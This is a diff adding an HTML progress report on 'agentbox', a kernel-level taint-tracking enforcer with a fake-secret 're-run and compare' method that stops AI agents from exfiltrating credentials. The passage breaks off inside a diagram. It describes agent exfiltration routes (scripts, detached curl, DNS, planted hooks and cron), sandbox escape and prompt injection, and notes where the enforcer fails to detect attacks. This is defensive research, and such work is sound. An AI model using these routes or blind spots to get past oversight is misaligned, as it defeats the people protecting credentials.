@@ -1,0 +1,726 @@
+<title>agentbox Progress Report</title>
+<meta name="claude:viewport-fit-sides" content="cover">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;700&family=IBM+Plex+Sans:ital,wght@0,400;0,500;0,600;1,400&family=IBM+Plex+Mono:wght@400;500&display=swap">
+<style>
+/* Layout: a single reading column (~70ch) with wide figures that break out to ~1000px; sections follow the real order of the work. */
+:root{
+  --bg:#f6f7f9; --surface:#ffffff; --fg:#17202b; --muted:#5a6675; --line:#d9dee5;
+  --accent:#0f766e; --accent-soft:#d5efec;
+  --secret:#b45309; --secret-soft:#fbe7cf;
+  --fake:#6d28d9; --fake-soft:#ebe3fb;
+  --ok:#15803d; --ok-soft:#dcf2e3; --bad:#b91c1c; --bad-soft:#f9dede;
+  --pending:#64748b; --pending-soft:#e7ebf0;
+  --f-display:"Space Grotesk", "Segoe UI", system-ui, sans-serif;
+  --f-body:"IBM Plex Sans", "Segoe UI", system-ui, sans-serif;
+  --f-mono:"IBM Plex Mono", ui-monospace, "SFMono-Regular", Menlo, monospace;
+}
+@media (prefers-color-scheme: dark){:root:not([data-theme="light"]){
+  --bg:#0f141a; --surface:#161d25; --fg:#e4e9ef; --muted:#9aa6b4; --line:#2a3440;
+  --accent:#2dd4bf; --accent-soft:#123b38;
+  --secret:#f59e0b; --secret-soft:#3d2a0c;
+  --fake:#a78bfa; --fake-soft:#2a2045;
+  --ok:#4ade80; --ok-soft:#12321f; --bad:#f87171; --bad-soft:#3b1717;
+  --pending:#94a3b8; --pending-soft:#232c37; color-scheme:dark}}
+:root[data-theme="dark"]{
+  --bg:#0f141a; --surface:#161d25; --fg:#e4e9ef; --muted:#9aa6b4; --line:#2a3440;
+  --accent:#2dd4bf; --accent-soft:#123b38;
+  --secret:#f59e0b; --secret-soft:#3d2a0c;
+  --fake:#a78bfa; --fake-soft:#2a2045;
+  --ok:#4ade80; --ok-soft:#12321f; --bad:#f87171; --bad-soft:#3b1717;
+  --pending:#94a3b8; --pending-soft:#232c37; color-scheme:dark}
+
+*{box-sizing:border-box}
+body{background:var(--bg);color:var(--fg);font-family:var(--f-body);font-size:16.5px;line-height:1.62;
+  padding-left:max(16px,env(safe-area-inset-left,0px));padding-right:max(16px,env(safe-area-inset-right,0px));padding-block:0 4rem}
+.wrap{max-width:1000px;margin:0 auto}
+.col{max-width:70ch}
+h1,h2,h3{font-family:var(--f-display);text-wrap:balance;line-height:1.2;margin:0}
+h1{font-size:clamp(2rem,5vw,3rem);letter-spacing:-.02em}
+h2{font-size:1.65rem;margin-bottom:.6rem}
+h3{font-size:1.1rem;margin:1.4rem 0 .4rem}
+p{margin:.6rem 0}
+.mono,code{font-family:var(--f-mono);font-size:.88em}
+.eyebrow{font-family:var(--f-mono);font-size:.75rem;text-transform:uppercase;letter-spacing:.12em;color:var(--accent)}
+.muted{color:var(--muted)}
+a{color:var(--accent)}
+
+header.hero{padding-block:3.2rem 2rem;border-bottom:1px solid var(--line)}
+.hero .lede{font-size:1.15rem;color:var(--muted);max-width:62ch;margin-top:1rem}
+.claim{margin-top:1.4rem;padding:1rem 1.2rem;border-left:3px solid var(--accent);background:var(--surface);max-width:70ch}
+.meta{display:flex;flex-wrap:wrap;gap:.5rem 1.4rem;margin-top:1.2rem;font-family:var(--f-mono);font-size:.8rem;color:var(--muted)}
+
+nav.toc{display:flex;flex-wrap:wrap;gap:.4rem;margin:1.4rem 0 0}
+nav.toc a{font-family:var(--f-mono);font-size:.78rem;padding:.25rem .6rem;border:1px solid var(--line);border-radius:4px;text-decoration:none;color:var(--fg);background:var(--surface)}
+nav.toc a:hover,nav.toc a:focus-visible{border-color:var(--accent);outline:none}
+
+section{padding-block:2.6rem 0}
+.step{font-family:var(--f-mono);font-size:.78rem;color:var(--muted);margin-bottom:.3rem}
+
+.fig{margin:1.4rem 0;background:var(--surface);border:1px solid var(--line);border-radius:6px;padding:1.2rem}
+.fig figcaption{font-size:.85rem;color:var(--muted);margin-top:.8rem}
+.scroll{overflow-x:auto}
+
+/* journey timeline */
+.timeline{display:grid;grid-template-columns:repeat(auto-fit,minmax(150px,1fr));gap:.6rem;margin:1.2rem 0}
+.tl{background:var(--surface);border:1px solid var(--line);border-radius:6px;padding:.8rem;min-width:0}
+.tl .n{font-family:var(--f-mono);font-size:.72rem;color:var(--accent)}
+.tl b{display:block;font-family:var(--f-display);font-size:.98rem;margin:.15rem 0}
+.tl span{font-size:.84rem;color:var(--muted);line-height:1.45;display:block}
+
+/* threat hierarchy */
+.tree{display:grid;gap:.9rem}
+.tier{display:grid;gap:.6rem}
+.tier-label{font-family:var(--f-mono);font-size:.72rem;text-transform:uppercase;letter-spacing:.1em;color:var(--muted)}
+.branches{display:grid;grid-template-columns:1fr 2.4fr;gap:.8rem}
+@media (max-width:720px){.branches{grid-template-columns:1fr}}
+.branch{border:1px dashed var(--line);border-radius:6px;padding:.7rem;min-width:0}
+.branch.in{border:1.5px solid var(--accent)}
+.branch h4{margin:0 0 .5rem;font-family:var(--f-display);font-size:.95rem}
+.chips{display:flex;flex-wrap:wrap;gap:.45rem}
+.chip{border-radius:5px;padding:.45rem .6rem;font-size:.84rem;line-height:1.35;background:var(--pending-soft);color:var(--fg);flex:1 1 150px;min-width:0}
+.chip small{display:block;color:var(--muted);font-size:.74rem}
+.chip.out{opacity:.62}
+.chip.pick{background:var(--accent-soft);outline:1.5px solid var(--accent)}
+.target{margin-top:.2rem;padding:.9rem 1rem;border-radius:6px;background:var(--accent);color:var(--surface);font-family:var(--f-display);font-weight:500}
+.target small{display:block;font-family:var(--f-body);font-weight:400;opacity:.9;font-size:.85rem}
+
+table{border-collapse:collapse;width:100%;font-size:.9rem}
+th,td{text-align:left;padding:.5rem .6rem;border-bottom:1px solid var(--line);vertical-align:top}
+th{font-family:var(--f-mono);font-size:.74rem;text-transform:uppercase;letter-spacing:.06em;color:var(--muted);font-weight:500}
+td.num,th.num{text-align:right;font-variant-numeric:tabular-nums;font-family:var(--f-mono);white-space:nowrap}
+tr.us td{background:var(--accent-soft)}
+
+.pill{display:inline-block;font-family:var(--f-mono);font-size:.7rem;padding:.08rem .45rem;border-radius:999px;white-space:nowrap}
+.pill.final{background:var(--ok-soft);color:var(--ok)}
+.pill.rerun{background:var(--pending-soft);color:var(--pending)}
+.pill.bad{background:var(--bad-soft);color:var(--bad)}
+
+/* svg diagram */
+svg text{font-family:var(--f-body);fill:var(--fg)}
+svg .lbl{font-size:13px}
+svg .sm{font-size:11px;fill:var(--muted)}
+svg .mn{font-family:var(--f-mono);font-size:11px;fill:var(--muted)}
+svg .box{fill:var(--surface);stroke:var(--line);stroke-width:1.5}
+svg .box-acc{fill:var(--accent-soft);stroke:var(--accent);stroke-width:1.5}
+svg .box-sec{fill:var(--secret-soft);stroke:var(--secret);stroke-width:1.5}
+svg .box-fake{fill:var(--fake-soft);stroke:var(--fake);stroke-width:1.5}
+svg .box-ok{fill:var(--ok-soft);stroke:var(--ok);stroke-width:1.5}
+svg .box-bad{fill:var(--bad-soft);stroke:var(--bad);stroke-width:1.5}
+svg .ln{stroke:var(--muted);stroke-width:1.5;fill:none}
+svg .ln-acc{stroke:var(--accent);stroke-width:1.8;fill:none}
+svg .ah{fill:var(--muted)}
+svg .ah-acc{fill:var(--accent)}
+svg .zone{fill:none;stroke:var(--line);stroke-dasharray:5 4;stroke-width:1.2}
+
+/* bar chart */
+.bars{display:grid;gap:.7rem}
+.brow{display:grid;grid-template-columns:minmax(120px,190px) 1fr;gap:.8rem;align-items:center}
+@media (max-width:560px){.brow{grid-template-columns:1fr}}
+.bname{font-size:.88rem;line-height:1.3}
+.bname small{display:block;color:var(--muted);font-size:.74rem}
+.btracks{display:grid;gap:.25rem;min-width:0}
+.track{position:relative;height:16px;background:var(--pending-soft);border-radius:3px}
+.fill{position:absolute;inset:0 auto 0 0;border-radius:3px}
+.fill.u{background:var(--accent)}
+.fill.s{background:var(--secret)}
+.bval{position:absolute;right:4px;top:50%;transform:translateY(-50%);font-family:var(--f-mono);font-size:.7rem;color:var(--fg);font-variant-numeric:tabular-nums}
+.legend{display:flex;flex-wrap:wrap;gap:1rem;font-size:.82rem;color:var(--muted);margin-bottom:.9rem}
+.sw{display:inline-block;width:12px;height:12px;border-radius:2px;vertical-align:-1px;margin-right:.35rem}
+.brow.us .bname{font-weight:600}
+
+.grid2{display:grid;grid-template-columns:repeat(auto-fit,minmax(260px,1fr));gap:.8rem}
+.card{background:var(--surface);border:1px solid var(--line);border-radius:6px;padding:1rem;min-width:0}
+.card h4{margin:0 0 .3rem;font-family:var(--f-display);font-size:1rem}
+.card p{font-size:.9rem;margin:.3rem 0}
+.big{font-family:var(--f-display);font-size:2rem;font-weight:700;font-variant-numeric:tabular-nums}
+.stats{display:grid;grid-template-columns:repeat(auto-fit,minmax(170px,1fr));gap:.8rem;margin:1rem 0}
+
+ul.clean{padding-left:1.1rem;margin:.5rem 0}
+ul.clean li{margin:.3rem 0}
+.callout{border-radius:6px;padding:.9rem 1rem;margin:1rem 0;font-size:.93rem}
+.callout.warn{background:var(--secret-soft)}
+.callout.note{background:var(--pending-soft)}
+footer{margin-top:3rem;padding-top:1.2rem;border-top:1px solid var(--line);font-size:.82rem;color:var(--muted)}
+@media (prefers-reduced-motion:no-preference){.fill{transition:width .6s ease}}
+</style>
+
+<div class="wrap">
+<header class="hero">
+  <div class="eyebrow">Progress report · Advanced OS project → workshop paper · 1 Dec 2026</div>
+  <h1>agentbox: stopping AI agents from leaking secrets without blocking their work</h1>
+  <p class="lede">How I went from benchmarking sandboxes, to reading the field, to narrowing on one problem, to building a kernel-level enforcer and a new way to decide when data may leave.</p>
+  <div class="claim"><b>One-sentence claim.</b> The system combines three parts: trajectory-aware labeling, kernel enforcement, and the twin. Kernel taint tracking stops AI agents from leaking credentials through scripts and background processes, but blocks almost all legitimate work that touches a credential. Re-running the blocked tool call with fake secrets, and letting out only the bytes that do not change, recovers that work without letting leaks through.</div>
+  <div class="meta"><span>Code: branch mvp/trajectory-enforcer</span><span>Kernel: Linux 6.8, BPF LSM</span><span>Status: evaluation re-runs in progress</span></div>
+  <nav class="toc" aria-label="Sections">
+    <a href="#journey">Journey</a><a href="#reading">Reading</a><a href="#narrowing">Narrowing</a><a href="#agentbox">agentbox</a><a href="#problem">Problem</a><a href="#pilots">Pilots</a><a href="#twin">Method</a><a href="#system">Full system</a><a href="#credflow">Benchmark</a><a href="#metrics">Metrics</a><a href="#results">Results</a><a href="#limits">Limits</a><a href="#honesty">Bugs found</a><a href="#next">Next</a><a href="#refs">References</a>
+  </nav>
+</header>
+
+<section id="journey">
+  <h2>The journey at a glance</h2>
+  <div class="timeline">
+    <div class="tl"><span class="n">1</span><b>Benchmark sandboxes</b><span>runc vs gVisor on replayed SWE-bench agent runs</span></div>
+    <div class="tl"><span class="n">2</span><b>Read the field</b><span>Field map, verified papers, reading notes</span></div>
+    <div class="tl"><span class="n">3</span><b>Narrow the scope</b><span>7 threat families → OS-visible, multi-step data theft</span></div>
+    <div class="tl"><span class="n">4</span><b>Build agentbox</b><span>eBPF labels across the whole process tree, rules R1–R5</span></div>
+    <div class="tl"><span class="n">5</span><b>Find the gap</b><span>Safe but blocks 88% of legitimate credential use</span></div>
+    <div class="tl"><span class="n">6</span><b>Pilots</b><span>E1 repeatable, E2 separates leaks, E3 integrity fails</span></div>
+    <div class="tl"><span class="n">7</span><b>Method: labels + kernel + twin</b><span>Re-run with fake secrets, guided by the labels, compare what leaves</span></div>
+    <div class="tl"><span class="n">8</span><b>Benchmark + evaluation</b><span>CredFlow (418 cases), real agent, limits</span></div>
+  </div>
+</section>
+
+<section id="start">
+  <div class="col">
+  <div class="step">Step 1</div>
+  <h2>Where I started: benchmarking sandboxes</h2>
+  <p>The first phase compared two container runtimes, runc (standard Docker) and runsc (gVisor), by replaying real coding-agent trajectories from SWE-bench. The lesson was that sandboxes decide <em>what a process may touch</em>, but they do not follow <em>what the agent does with data</em> across many steps. An agent can read a key in one step and send it three steps later through a script it wrote itself.</p>
+  <p>That replay harness was kept and later reused to check that the new enforcer does not break or slow down normal agent work.</p>
+  </div>
+</section>
+
+<section id="reading">
+  <div class="col">
+  <div class="step">Step 2</div>
+  <h2>Reading the field</h2>
+  <p>I built a map of agent-security research with verified links and reading notes (papers stored in Google Drive and the git repo). Each paper got three one-line answers: what they do, what they do not do that we do, and which number or claim can be cited.</p>
+  </div>
+  <div class="fig scroll">
+  <table>
+    <thead><tr><th>Paper</th><th>Role for this work</th><th>Key takeaway</th></tr></thead>
+    <tbody>
+      <tr><td><b>ActPlane</b> <span class="mono muted">2606.25189</span></td><td>Closest system, baseline</td><td>Kernel-level labels for agents; over-tainting is its stated limit</td></tr>
+      <tr><td><b>ContractWarden</b> <span class="mono muted">2609.38248</span></td><td>Same mechanism family</td><td>Declassification left as future work</td></tr>
+      <tr><td><b>MELON</b> <span class="mono muted">2502.05174</span></td><td>Re-execution, LLM level</td><td>Re-running an agent detects attacks; ours re-runs at the OS level</td></tr>
+      <tr><td><b>Agent Security is a Systems Problem</b> <span class="mono muted">2605.18991</span></td><td>Framing</td><td>Calls for a causal, interventional view of agent flows</td></tr>
+      <tr><td><b>Balkanization SoK</b> <span class="mono muted">2607.05743</span></td><td>Framing</td><td>Defense types are rarely compared on the same attacks</td></tr>
+      <tr><td><b>TightLip</b> (NSDI 2007), <b>Secure Multi-Execution</b> (S&amp;P 2010), <b>Shadow execution</b> (ACSAC 2008)</td><td>Prior art of the core idea</td><td>Run with scrubbed or different secrets and compare outputs</td></tr>
+      <tr><td><b>Flume</b> (SOSP 2007)</td><td>Label model</td><td>OS-level information-flow control, who may declassify</td></tr>
+      <tr><td><b>FIDES</b>, <b>Progent</b>, <b>Conseca</b>, <b>BashArena</b></td><td>Related work, datasets</td><td>Model-level labels, policy languages, sabotage and exfiltration tasks</td></tr>
+    </tbody>
+  </table>
+  </div>
+</section>
+
+<section id="narrowing">
+  <div class="col">
+  <div class="step">Step 3</div>
+  <h2>Narrowing down: the threat hierarchy</h2>
+  <p>I read the classifications of agent threats and sorted every threat into seven families. For each I asked one question: does the cause sit <em>inside the AI model</em>, or do its <em>effects show up in the operating system</em> (files, programs, network)? Then I narrowed in three cuts.</p>
+  </div>
+  <figure class="fig">
+    <div class="tree">
+      <div class="tier">
+        <div class="tier-label">Level 1 · Agent security threats, by where an enforcer can see them</div>
+        <div class="branches">
+          <div class="branch"><h4>Cause inside the model</h4>
+            <div class="chips">
+              <div class="chip out">Hijack the agent<small>prompt injection, poisoned tools and memory (AgentDojo, ASB, MCPTox)</small></div>
+              <div class="chip out">Misuse by the user<small>harmful requests, malware (AgentHarm, RedCode-Gen)</small></div>
+            </div>
+          </div>
+          <div class="branch in"><h4>Effects visible to the OS</h4>
+            <div class="chips">
+              <div class="chip out">Escape the box<small>kernel exploits, docker.sock (SandboxEscapeBench)</small></div>
+              <div class="chip pick">Steal data<small>read secret then send, hide it in a script, DNS (BashArena, OS-Harm, ActPlane)</small></div>
+              <div class="chip out">Break things<small>delete files, corrupt config (YoloFS, RedCode)</small></div>
+              <div class="chip out">Gain power<small>privilege escalation, disable defenses (LinuxArena)</small></div>
+              <div class="chip pick">Hide in time<small>innocent-looking chains, plant now run later: hooks, cron (STAC, RedCode)</small></div>
+            </div>
+          </div>
+        </div>
+      </div>
+      <div class="tier">
+        <div class="tier-label">Level 2 · Inside the OS-visible branch, keep what is about data and actions flowing over several steps</div>
+        <div class="chips">
+          <div class="chip pick">Steal data<small>a secret moves through files, pipes, scripts, background processes</small></div>
+          <div class="chip pick">Hide in time<small>the dangerous effect happens steps later or in a detached process</small></div>
+        </div>
+      </div>
+      <div class="tier">
+        <div class="tier-label">Level 3 · Paper target</div>
+        <div class="target">Confidentiality of credentials over a multi-step agent session, enforced at the OS level<small>Where single-command guards fail, and where the open problem is over-blocking (declassification).</small></div>
+      </div>
+    </div>
+    <figcaption>Solid outline: kept. Faded: deliberately out of scope and cited as related work. Kernel escapes are a separate field; deletion is better handled by backups and rollback; resource abuse by cgroup limits; quiet sabotage cannot be judged by the OS.</figcaption>
+  </figure>
+  <div class="col">
+  <p>The narrowing decided the rest of the project:</p>
+  <ul class="clean">
+    <li><b>Baselines</b>: systems in the same slice (ActPlane-style kernel policy, a tool-level command filter, Anthropic's sandbox runtime srt).</li>
+    <li><b>Metrics</b>: legitimate work completed against leaks blocked, measured by what really reaches the server.</li>
+    <li><b>The gap</b>: inside this slice, the known open problem is over-blocking. That became the method.</li>
+    <li><b>The boundary was confirmed by data</b>: pilot E3 shows the method does not detect prompt injection, so integrity stays out of scope.</li>
+  </ul>
+  </div>
+</section>
+
+<section id="agentbox">
+  <div class="col">
+  <div class="step">Step 4</div>
+  <h2>What I built first: agentbox</h2>
+  <p>agentbox is an enforcer built on eBPF security hooks in the Linux kernel (BPF LSM). It labels data as it moves through <em>all</em> of the agent's processes and blocks dangerous sequences that a tool-level guard misses when the agent writes a script or detaches a process. It works with any agent, because it only sees the operating system.</p>
+  </div>
+  <figure class="fig scroll">
+    <svg viewBox="0 0 940 300" width="940" height="300" role="img" aria-label="agentbox architecture: the agent's client sends tool calls into a session; kernel hooks label processes and files and enforce rules R1 to R5">
+      <defs>
+        <marker id="a1" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0,0 L10,5 L0,10 z" class="ah"/></marker>
+      </defs>
+      <rect x="10" y="40" width="160" height="80" rx="6" class="box"/>
+      <text x="90" y="72" text-anchor="middle" class="lbl">AI agent client</text>
+      <text x="90" y="92" text-anchor="middle" class="sm">model + tool loop</text>
+      <text x="90" y="108" text-anchor="middle" class="sm">(outside the session)</text>
+      <line x1="170" y1="80" x2="228" y2="80" class="ln" marker-end="url(#a1)"/>
+      <text x="199" y="70" text-anchor="middle" class="mn">bash</text>
+
+      <rect x="232" y="16" width="440" height="150" rx="8" class="zone"/>
+      <text x="246" y="36" class="mn">agentbox session (cgroup): every child inherits labels</text>
+      <rect x="250" y="50" width="120" height="44" rx="5" class="box"/>
+      <text x="310" y="77" text-anchor="middle" class="lbl">bash</text>
+      <rect x="400" y="50" width="120" height="44" rx="5" class="box-sec"/>
+      <text x="460" y="70" text-anchor="middle" class="lbl">python script</text>
+      <text x="460" y="86" text-anchor="middle" class="sm">label SECRET</text>
+      <rect x="540" y="50" width="118" height="44" rx="5" class="box-sec"/>
+      <text x="599" y="70" text-anchor="middle" class="lbl">detached curl</text>
+      <text x="599" y="86" text-anchor="middle" class="sm">inherits SECRET</text>
+      <line x1="370" y1="72" x2="398" y2="72" class="ln" marker-end="url(#a1)"/>
+      <line x1="520" y1="72" x2="538" y2="72" class="ln" marker-end="url(#a1)"/>
+      <rect x="250" y="110" width="150" height="40" rx="5" class="box-sec"/>
+      <text x="325" y="134" text-anchor="middle" class="lbl">~/.aws/credentials</text>
+      <rect x="420" y="110" width="150" height="40" rx="5" class="box-sec"/>
+      <text x="495" y="128" text-anchor="middle" class="lbl">/tmp/notes.txt</text>
+      <text x="495" y="143" text-anchor="middle" class="sm">copy: SECRET too</text>
+      <path d="M400 112 C 410 104, 420 100, 430 96" class="ln" marker-end="url(#a1)"/>
+
+      <rect x="10" y="200" width="920" height="88" rx="8" class="box-acc"/>
+      <text x="26" y="222" class="lbl" font-weight="600">Linux kernel · BPF LSM hooks</text>
+      <text x="26" y="242" class="mn">task_alloc · file_open · file_permission · inode_create · inode_rename · bprm_check · socket_connect</text>
+      <text x="26" y="266" class="sm">Labels keyed by (device, inode): SECRET · AGENT_CODE · SYSTEM_CFG · CFG_DIR    ·    JSONL decision log</text>
+      <line x1="460" y1="166" x2="460" y2="198" class="ln" marker-end="url(#a1)"/>
+
+      <rect x="700" y="16" width="230" height="170" rx="8" class="box"/>
+      <text x="716" y="38" class="lbl" font-weight="600">Rules</text>
+      <text x="716" y="60" class="sm">R1 SECRET process → connect out: deny</text>
+      <text x="716" y="82" class="sm">R2 overwrite system config: deny</text>
+      <text x="716" y="104" class="sm">R3 create in config dir: deny</text>
+      <text x="716" y="126" class="sm">R4 run agent code outside session: deny</text>
+      <text x="716" y="148" class="sm">R5 connect to blocked unix socket: deny</text>
+      <text x="716" y="172" class="mn">git hooks, .bashrc, cron …</text>
+    </svg>
+    <figcaption>Taint follows reads and writes through files and pipes, and children inherit their parent's labels. So a secret copied to a staging file, encoded, or sent by a detached process is still caught by R1.</figcaption>
+  </figure>
+  <div class="col">
+  <p><b>First tests.</b> 24 attacks (6 attack types × direct, script, Python, detached, move variants) and 10 normal tasks. The tool-level command filter was beaten by every script and Python variant; agentbox stopped all 24 attacks.</p>
+  </div>
+</section>
+
+<section id="problem">
+  <div class="col">
+  <div class="step">Step 5</div>
+  <h2>The problem: safe, but too strict</h2>
+  <p>agentbox blocks nearly every legitimate task that <em>reads</em> a credential and then uses the network for something else: only <b>12%</b> of the legitimate cases in my benchmark completed. Labels record that a process <em>saw</em> the secret. They cannot say whether what it <em>sends</em> depends on the secret. This is called over-tainting, and both ActPlane and ContractWarden list the fix (declassification) as open.</p>
+  </div>
+</section>
+
+<section id="pilots">
+  <div class="col">
+  <div class="step">Step 6</div>
+  <h2>Pilot experiments before committing</h2>
+  </div>
+  <div class="grid2">
+    <div class="card"><h4>E1 · Are agent steps repeatable?</h4><div class="big">99.2%</div><p>of 7,628 real agent steps produced identical effects when run again. Median step 0.08 s. Re-running a step is cheap and reliable.</p></div>
+    <div class="card"><h4>E2 · Do fake secrets separate leaks?</h4><div class="big">70 / 70</div><p>leaks detected, and 3 / 3 over-blocked tasks released.</p></div>
+    <div class="card"><h4>E3 · Does it catch integrity attacks?</h4><div class="big">0 / 10</div><p>prompt-injection attacks detected. A useful negative result: the method protects confidentiality, not integrity.</p></div>
+  </div>
+</section>
+
+<section id="twin">
+  <div class="col">
+  <div class="step">Step 7</div>
+  <h2>My method: interventional declassification ("the twin")</h2>
+  <p>Instead of guessing whether a secret flows, ask by intervention. When the kernel blocks a step because it holds a secret, run the step again as copies that differ only in the secret's value. If every copy sends the same bytes, those bytes carry no information about the secret and may leave. If they differ, the secret is flowing and the step is blocked.</p>
+  </div>
+  <figure class="fig scroll">
+    <svg viewBox="0 0 960 470" width="960" height="470" role="img" aria-label="Twin pipeline: fast path, kernel denial, re-run as real and fake copies in private networks, broker compares bytes, allow or deny, commit">
+      <defs>
+        <marker id="a2" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0,0 L10,5 L0,10 z" class="ah"/></marker>
+        <marker id="a3" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0,0 L10,5 L0,10 z" class="ah-acc"/></marker>
+      </defs>
+      <!-- row 1: fast path -->
+      <text x="10" y="22" class="mn">ATTEMPT 0 · FAST PATH (every step)</text>
+      <rect x="10" y="34" width="150" height="58" rx="6" class="box"/>
+      <text x="85" y="59" text-anchor="middle" class="lbl">Tool call</text>
+      <text x="85" y="77" text-anchor="middle" class="sm">one bash command</text>
+      <line x1="160" y1="63" x2="198" y2="63" class="ln" marker-end="url(#a2)"/>
+      <rect x="200" y="34" width="200" height="58" rx="6" class="box"/>
+      <text x="300" y="56" text-anchor="middle" class="lbl">Run on an overlay copy</text>
+      <text x="300" y="74" text-anchor="middle" class="sm">real network, agentbox enforcing</text>
+      <line x1="400" y1="63" x2="438" y2="63" class="ln" marker-end="url(#a2)"/>
+      <rect x="440" y="30" width="170" height="66" rx="6" class="box"/>
+      <text x="525" y="56" text-anchor="middle" class="lbl">Kernel denied a</text>
+      <text x="525" y="74" text-anchor="middle" class="lbl">connect (R1)?</text>
+      <line x1="610" y1="63" x2="728" y2="63" class="ln" marker-end="url(#a2)"/>
+      <text x="668" y="55" text-anchor="middle" class="mn">no</text>
+      <rect x="730" y="34" width="220" height="58" rx="6" class="box-ok"/>
+      <text x="840" y="56" text-anchor="middle" class="lbl">Commit changes, return</text>
+      <text x="840" y="74" text-anchor="middle" class="sm">labels kept (cp in place / rename)</text>
+      <line x1="525" y1="96" x2="525" y2="138" class="ln" marker-end="url(#a2)"/>
+      <text x="537" y="122" class="mn">yes: discard overlay</text>
+
+      <!-- row 2: twin -->
+      <text x="10" y="132" class="mn">ATTEMPT 1 · THE TWIN</text>
+      <rect x="10" y="144" width="250" height="122" rx="6" class="box"/>
+      <text x="22" y="166" class="lbl" font-weight="600">Find every secret the step read</text>
+      <text x="22" y="186" class="sm">kernel taint_read events, incl. copies</text>
+      <text x="22" y="202" class="sm">(inode → path)</text>
+      <text x="22" y="226" class="lbl" font-weight="600">Make format-preserving fakes</text>
+      <text x="22" y="246" class="mn">AKIA7Q2… → AKIM3X9…</text>
+      <text x="22" y="260" class="mn">base64(user:pass) stays decodable</text>
+      <line x1="260" y1="205" x2="298" y2="205" class="ln" marker-end="url(#a2)"/>
+
+      <rect x="300" y="144" width="130" height="54" rx="6" class="box-sec"/>
+      <text x="365" y="166" text-anchor="middle" class="lbl">R · real</text>
+      <text x="365" y="184" text-anchor="middle" class="sm">real secrets</text>
+      <rect x="300" y="212" width="130" height="54" rx="6" class="box-fake"/>
+      <text x="365" y="234" text-anchor="middle" class="lbl">T1…Tk · fake</text>
+      <text x="365" y="252" text-anchor="middle" class="sm">fake secrets</text>
+      <text x="365" y="284" text-anchor="middle" class="sm">each in its own overlay</text>
+      <text x="365" y="299" text-anchor="middle" class="sm">and private network ns</text>
+
+      <line x1="430" y1="171" x2="498" y2="195" class="ln" marker-end="url(#a2)"/>
+      <line x1="430" y1="239" x2="498" y2="215" class="ln" marker-end="url(#a2)"/>
+      <text x="464" y="160" text-anchor="middle" class="mn">TCP, DNS</text>
+
+      <rect x="500" y="144" width="230" height="122" rx="6" class="box-acc"/>
+      <text x="615" y="166" text-anchor="middle" class="lbl" font-weight="600">Broker (lockstep)</text>
+      <text x="512" y="188" class="sm">· pair connections by destination + first line</text>
+      <text x="512" y="206" class="sm">· TLS opened with a session CA</text>
+      <text x="512" y="224" class="sm">· forward R's bytes only up to what</text>
+      <text x="512" y="240" class="sm">  every fake copy sent identically</text>
+      <text x="512" y="258" class="sm">· server reply goes to all copies</text>
+
+      <line x1="730" y1="185" x2="788" y2="168" class="ln-acc" marker-end="url(#a3)"/>
+      <line x1="730" y1="225" x2="788" y2="244" class="ln" marker-end="url(#a2)"/>
+      <rect x="790" y="140" width="160" height="56" rx="6" class="box-ok"/>
+      <text x="870" y="162" text-anchor="middle" class="lbl">Same bytes</text>
+      <text x="870" y="180" text-anchor="middle" class="sm">allow + commit R</text>
+      <rect x="790" y="216" width="160" height="56" rx="6" class="box-bad"/>
+      <text x="870" y="238" text-anchor="middle" class="lbl">Bytes differ</text>
+      <text x="870" y="256" text-anchor="middle" class="sm">deny, discard everything</text>
+
+      <!-- server -->
+      <rect x="500" y="300" width="230" height="44" rx="6" class="box"/>
+      <text x="615" y="327" text-anchor="middle" class="lbl">Real server (internet)</text>
+      <line x1="615" y1="266" x2="615" y2="298" class="ln-acc" marker-end="url(#a3)"/>
+      <text x="625" y="288" class="mn">only safe bytes</text>
+
+      <!-- options -->
+      <rect x="10" y="368" width="940" height="92" rx="6" class="box"/>
+      <text x="24" y="390" class="lbl" font-weight="600">Options, each built to close a measured weak spot</text>
+      <text x="24" y="412" class="sm">Noise mask (S copy): ignore random ids and timestamps   ·   Isolation: private /tmp, IPC and process table per copy</text>
+      <text x="24" y="432" class="sm">Command-text check: a secret pasted into the command is faked too   ·   DNS rule: secret DNS lookups go through the broker</text>
+      <text x="24" y="452" class="sm">Allow rules: endpoints that are meant to receive a key (the project's own API) pass uncompared   ·   twinfull = isolation + command check + DNS rule</text>
+    </svg>
+    <figcaption>One bash tool call is one step. Steps that read no secret never reach attempt 1, so they pay only for the overlay and the commit.</figcaption>
+  </figure>
+  <div class="col">
+  <h3>Guarantee, informally</h3>
+  <p>For a released step, every byte that left was produced identically by k runs in which every secret input had a different value. So the bytes depend only on the step's non-secret inputs, for the values tried (noninterference by testing).</p>
+  <h3>What is new</h3>
+  <p>The "run twice and compare" idea is old (TightLip, secure multi-execution, shadow execution, MELON). New here: agent tool calls as the unit of re-execution, triggered by the kernel's own denial as the missing declassification step of kernel taint tracking; the label-preserving transactional commit; the benchmark and evaluation; and measured limits.</p>
+  </div>
+</section>
+
+<section id="system">
+  <div class="col">
+  <h2>The full system: three parts in one loop</h2>
+  <p>agentbox-twin is not the twin alone. It combines three parts that depend on each other. The labels follow data along the agent's whole trajectory, the kernel rules turn dangerous sequences into denials, and the twin decides which of those denials were over-blocking.</p>
+  </div>
+  <div class="grid2">
+    <div class="card"><h4>1 · Trajectory-aware labeling</h4><p>Labels live on files (by inode) and on processes, and move with every read, write, pipe and child process. They persist across tool calls, so a secret copied in step 1 is still SECRET when step 3 sends it. Code the agent writes gets AGENT_CODE.</p></div>
+    <div class="card"><h4>2 · Kernel enforcement (BPF LSM)</h4><p>Rules R1–R5 act on what the labels say: a SECRET process may not connect out; no writes to system config or config dirs; agent-written code may not run outside the session (git hooks, cron); no blocked sockets. This catches script, Python and detached variants that tool-level guards miss.</p></div>
+    <div class="card"><h4>3 · The twin (declassification)</h4><p>Triggered only by an R1 denial. It reads the kernel's label events to find every secret the step read, including propagated copies, fakes all of them, and compares what leaves. Its commit keeps the labels, so tracking continues in the next step. R2–R5 stay hard denials.</p></div>
+  </div>
+  <figure class="fig scroll">
+    <svg viewBox="0 0 960 330" width="960" height="330" role="img" aria-label="Example trajectory: step 1 copies a key and the copy becomes SECRET; step 2 fetches docs after reading a key and the twin allows it; step 3 sends the copy, the twin fakes the key and the copy, bytes differ, deny">
